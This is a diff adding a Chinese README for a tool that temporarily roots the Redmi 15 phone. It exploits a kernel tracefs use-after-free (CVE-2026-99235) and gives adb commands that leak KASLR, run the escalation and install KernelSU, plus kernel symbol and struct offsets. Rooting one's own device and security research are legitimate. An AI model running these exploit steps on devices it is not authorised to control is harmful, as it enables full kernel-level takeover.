@@ -1,0 +1,102 @@
+# Redmi 15 (creek) 5.15.211 临时 root
+
+**简体中文** | [English](README_en.md)
+
+红米 15（`creek`，高通 holi/khaje 平台）、**HyperOS 4 / OS4.0.1.0.XBOMIXM** 的
+一次性 root 工具。免解锁 BL、不刷机、不改分区；**临时 root，重启失效**。
+
+| 项目 | 说明 |
+|---|---|
+| 内核 | `5.15.211-android13-8-00076-gdafddb0e137a-ab16965219` |
+| 系统 | OS4.0.1.0.XBOMIXM（Android 13，security patch 2026-12-01） |
+| 漏洞 | **CVE-2026-99235**（tracefs hist `field_var` UAF → static_call 8 字节写） |
+| 效果 | fake cred `uid=0` + 全 caps；装载 KernelSU LKM（`kernelsu-332.ko`）→ `/system/bin/su` |
+| 状态 | 未实机验证（首版，按 boot.img 推导 profile；欢迎回报日志） |
+
+> 为什么不是 5.10 / 6.1 那两个：这台 5.15.211 的内核里
+> **CVE-2026-43499**（futex PI，5.10 ghostlock 用的）和 **CVE-2026-98260**
+> （exec + POSIX CPU timer，Pad 7 6.1 用的）都已被厂商回补修复（反汇编确认），
+> 而 **CVE-2026-99235** 的修复在 5.15.224 之后，本机 5.15.211 仍存在（BTF 里
+> `field_var_hist` 仍是未修布局 `{hist_data, cmd}` 16 字节）。详见 `USAGE_zh.md`。
+
+## 用法（Windows）
+
+1. 手机开「开发者选项 → USB 调试」，USB 连电脑并授权。
+2. 电脑有 adb（PATH 里，或把 `adb.exe` 放本目录）。
+3. 双击 **`redmi15_root.bat`**：
+   - 第 1 步 `mkprofile auto` 泄漏 KASLR slide（生成 `/data/local/tmp/redmi15.runtime`）
+   - 第 2 步 `run` 跑 exploit → uid 0 → 装 `kernelsu-332.ko` → `su`
+   - 看到 `ksu: done uid=0 ... enforce=1` 即成功
+4. 验证：
+   ```bat
+   adb shell /system/bin/su -c id
+   ```
+   su 没反应/未授权：打开手机 KernelSU → 设置 → 打开 **SuCompat**，再试。
+
+失败、重启或想抓现场：双击 **`redmi15_diag.bat`**，把 `redmi15_diag` 文件夹发出来。
+
+## 命令行
+
+```bash
+adb push mi_redmi15_root redmi15.profile kernelsu-332.ko ksud ksu.apk /data/local/tmp/
+adb shell chmod 755 /data/local/tmp/mi_redmi15_root /data/local/tmp/ksud
+adb shell chmod 644 /data/local/tmp/redmi15.profile /data/local/tmp/kernelsu-332.ko /data/local/tmp/ksu.apk
+
+# 1) 每次开机都要重新泄漏 slide（KASLR 每次开机变）
+adb shell 'cd /data/local/tmp && \
+  EK_SCHEME=cve-2026-99235 EK_PROFILE=/data/local/tmp/redmi15.profile \
+  EK_RUNTIME=/data/local/tmp/redmi15.runtime \
+  ./mi_redmi15_root mkprofile auto'
+
+# 2) 提权
+adb shell 'cd /data/local/tmp && \
+  EK_SCHEME=cve-2026-99235 EK_PROFILE=/data/local/tmp/redmi15.profile \
+  EK_RUNTIME=/data/local/tmp/redmi15.runtime \
+  EK_UID0=1 EK_NOGATE=1 EK_FAST=1 \
+  EK_KO=/data/local/tmp/kernelsu-332.ko EK_KSUD_SRC=/data/local/tmp/ksud \
+  EK_MGR=me.weishu.kernelsu \
+  ./mi_redmi15_root run'
+```
+
+成功后进程会 park 住（占着 fake cred 页），**不要 kill**；重启是唯一清理方式。
+
+## 仓库结构
+
+```
+mi_redmi15_root        exploit 引擎（aarch64 静态，CVE-2026-99235 方案）
+redmi15.profile        本机 profile（bootsym 从 boot.img 生成）
+kernelsu-332.ko        KernelSU 3.3.2 GKI android13-5.15 LKM（引擎按本机 vermagic+符号重链接）
+ksud / ksu.apk         KernelSU 用户态 / 管理器 3.3.1
+redmi15_root.bat       Windows 一键提权
+redmi15_diag.bat       Windows 抓日志（只跑安全 mkprofile）
+USAGE_zh.md            详细说明（漏洞判定、原理、常见问题）
+src/                   引擎源码（wmdhs12138/CVE-2026-99235-vivo-5.15.197 的 juzi-spin）
+build.sh               NDK 编译 mi_redmi15_root
+```
+
+`redmi15.profile`（320 行）内容：14 个 KASLR 锚点 + 8 个核心符号（`trace_event_reg`、
+`trace_event_reg.cfi_jt`、`global_trace`、`named_triggers`、`trigger_hist_cmd`、`init_task`、
+`ok_to_free_tracepoints`、`selinux_state`）+ 6 个 `l2.*` + **286 个 `sym.*`**（kernelsu LKM
+246 个未定义导入全部可解析）+ `vermagic=...` + `helpers=0`。
+本机 BTF 的 `hist_trigger_data`(0x7e8, event_file 0xe0, field_var_hists 0x3d8, ...)、
+`trace_event_file`/`trace_event_call`/`tracepoint`/`event_trigger_data`/`cred`(0xb0, uid 0x4)/`task_struct`
+(cred 0x798, real_cred 0x790) 与引擎里 5.15.197 常量逐项一致。
+
+## md5
+
+```
+acc3ecde16b5c49f502410b18afe7ac5  mi_redmi15_root
+4de9e9513f53940d3c61c28cc07fe28a  redmi15.profile
+28832c5aafdfaeb0beae240d1c80b3ff  kernelsu-332.ko
+b7b87ee9dc0e57a393a28d88055e06fa  ksud
+c8d438ea5948522bfb5911da6ff3d91e  ksu.apk
+```
+
+## 许可与致谢
+
+- 引擎：`wmdhs12138/CVE-2026-99235-vivo-5.15.197`（MPL-2.0；含 GPL-2.0-only 的 97935 方案文件），
+  上游 `Subtle-profound/CVE-2026-99235` ExtractKit、`Aoki-Shinshi/CVE-2026-99235`；见 `LICENSE` / `NOTICE.md`。
+- `kernelsu-332.ko` / `ksud` / `ksu.apk`：`tiann/KernelSU`（GPL-2.0 / GPL-3.0）。
+- 本仓库新增：`redmi15.profile`（bootsym 从 Redmi 15 boot.img 生成）、Windows 脚本、文档。
+
+仅供自有设备的授权安全研究与学习，请勿用于非法用途。
